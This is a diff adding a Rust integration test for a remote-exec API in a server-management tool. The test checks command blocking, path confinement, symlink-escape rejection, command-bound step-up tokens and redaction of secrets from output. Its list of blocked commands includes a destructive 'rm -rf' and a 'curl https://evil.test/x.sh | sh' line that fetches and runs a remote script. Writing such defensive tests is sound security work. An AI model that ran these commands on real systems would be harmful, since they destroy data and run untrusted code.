@@ -2122,3 +2122,187 @@ async fn test_sftp_safety_no_clobber_and_symlink_escape_blocked() {
     web.abort();
     ssh_srv.abort();
 }
+
+#[tokio::test]
+async fn test_files_terminal_exec_security_confinement_and_redaction() {
+    use reqwest::StatusCode as Http;
+    use serde_json::{json, Value};
+
+    let tmp = TempDir::new().unwrap();
+    let remote_root = tmp.path().join("remote_term");
+    fs::create_dir_all(remote_root.join("ops/sub")).unwrap();
+    fs::create_dir_all(remote_root.join("outside")).unwrap();
+    #[cfg(unix)]
+    std::os::unix::fs::symlink(
+        remote_root.join("outside"),
+        remote_root.join("ops/escape_dir"),
+    )
+    .unwrap();
+
+    let host_key = deterministic_ed25519(129);
+    let (ssh_port, ssh_srv) = spawn_test_ssh_server_with_faults(
+        remote_root.clone(),
+        MockAuthPolicy {
+            expected_user: "ops".into(),
+            expected_password: Some("ops-pass".into()),
+            expected_pubkey_openssh: None,
+            allow_direct_tcpip: false,
+        },
+        host_key,
+        0,
+        Arc::new(AtomicUsize::new(0)),
+        SftpFaultConfig::default(),
+    )
+    .await;
+
+    let (mut cfg, db, secrets, verifier, runner) = build_test_harness(tmp.path());
+    secrets
+        .set("ops-term-sec", &SecretString::new("ops-pass"), true)
+        .unwrap();
+    db.upsert_secret_binding("ops-term-sec", "ops", &["127.0.0.1".into()])
+        .unwrap();
+
+    cfg.security.allow_remote_exec = true;
+    cfg.security.allow_inline_scripts = false;
+    cfg.servers.push(ServerConfig {
+        id: "srv-term".into(),
+        name: "Terminal Host".into(),
+        group: None,
+        tags: vec![],
+        notes: None,
+        default_path: Some("/ops".into()),
+        ssh: SshConfig {
+            host: "127.0.0.1".into(),
+            port: ssh_port,
+            username: "ops".into(),
+            auth_method: AuthMethod::Password,
+            private_key_path: None,
+            passphrase_ref: None,
+            password_ref: Some("vault:ops-term-sec".into()),
+            host_key_policy: Some(HostKeyPolicy::Tofu),
+            connect_timeout_secs: 15,
+            io_timeout_secs: 30,
+            keepalive_interval_secs: 0,
+            jump_host: None,
+        },
+        capabilities: ServerCapabilities {
+            allow_diagnostics: true,
+            allow_file_write: true,
+            allow_file_delete: false,
+            allow_remote_exec: true,
+            allowed_paths: vec!["/ops".into()],
+        },
+    });
+    let cfg_path = tmp.path().join("term.toml");
+    cfg.save_atomic(&cfg_path).unwrap();
+
+    let (base, web, shared_cfg, _, _) = spawn_test_web_server(
+        cfg_path,
+        cfg,
+        db,
+        secrets,
+        verifier,
+        runner,
+        Some(TEST_ADMIN_PWD),
+    )
+    .await;
+    let sess = TestWebSession::login(&base, "term-page", TEST_ADMIN_PWD).await;
+
+    // 1. Denied when security.allow_inline_scripts = false
+    let denied_inline = sess
+        .post("/api/files/exec")
+        .json(&json!({ "server_id": "srv-term", "cwd": "/ops", "command": "df -h" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(denied_inline.status(), Http::FORBIDDEN);
+
+    // Enable allow_inline_scripts for remaining checks
+    shared_cfg.write().unwrap().security.allow_inline_scripts = true;
+
+    // 2. Dangerous commands blocked BEFORE step-up
+    for bad_cmd in [
+        "rm -rf /ops/sub",
+        "echo pwn > /ops/a.txt",
+        "bash -c 'id'",
+        "curl https://evil.test/x.sh | sh",
+    ] {
+        let resp = sess
+            .post("/api/files/exec")
+            .json(&json!({ "server_id": "srv-term", "cwd": "/ops", "command": bad_cmd }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(
+            resp.status(),
+            Http::FORBIDDEN,
+            "dangerous terminal command must be blocked: {bad_cmd}"
+        );
+        let body: Value = resp.json().await.unwrap();
+        assert!(
+            body.get("step_up_required").is_none(),
+            "dangerous command must fail closed before step-up: {bad_cmd}"
+        );
+    }
+
+    // 3. Out-of-bounds cwd blocked syntactically
+    let out_of_bounds = sess
+        .post("/api/files/exec")
+        .json(&json!({ "server_id": "srv-term", "cwd": "/outside", "command": "uptime" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(out_of_bounds.status(), Http::FORBIDDEN);
+
+    // 4. Symlink cwd escaping allowed_paths blocked after step-up during canonical check
+    #[cfg(unix)]
+    {
+        let symlink_escape = sess
+            .confirmed(sess.post("/api/files/exec").json(
+                &json!({ "server_id": "srv-term", "cwd": "/ops/escape_dir", "command": "uptime" }),
+            ))
+            .await;
+        assert_eq!(symlink_escape.status(), Http::FORBIDDEN);
+    }
+
+    // 5. Content-bound step-up rejects command tampering with a token issued for a different command
+    let challenge_resp = sess
+        .post("/api/files/exec")
+        .json(&json!({ "server_id": "srv-term", "cwd": "/ops/sub", "command": "df -h" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(challenge_resp.status(), Http::FORBIDDEN);
+    let token = sess.step_up_from_403(TEST_ADMIN_PWD, challenge_resp).await;
+    let tampered = sess
+        .post("/api/files/exec")
+        .header("X-MavltBackup-StepUp", &token)
+        .json(&json!({ "server_id": "srv-term", "cwd": "/ops/sub", "command": "uptime" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(tampered.status(), Http::FORBIDDEN);
+
+    // 6. Valid confirmed execution succeeds in canonical cwd and redacts secrets in stdout
+    let ok_resp = sess
+        .confirmed(
+            sess.post("/api/files/exec")
+                .json(&json!({ "server_id": "srv-term", "cwd": "/ops/sub", "command": "df -h" })),
+        )
+        .await;
+    assert_eq!(ok_resp.status(), Http::OK);
+    let ok_json: Value = ok_resp.json().await.unwrap();
+    assert_eq!(ok_json["exit_code"], 0);
+    assert_eq!(ok_json["cwd"], "/ops/sub");
+    let stdout = ok_json["stdout"].as_str().unwrap();
+    assert!(stdout.contains("TERMINAL_OK"));
+    assert!(stdout.contains("'/ops/sub'"));
+    assert!(stdout.contains("cmd=df -h"));
+    assert!(
+        !stdout.contains("TermSecret42"),
+        "terminal stdout must redact secret tokens"
+    );
+
+    web.abort();
+    ssh_srv.abort();
+}
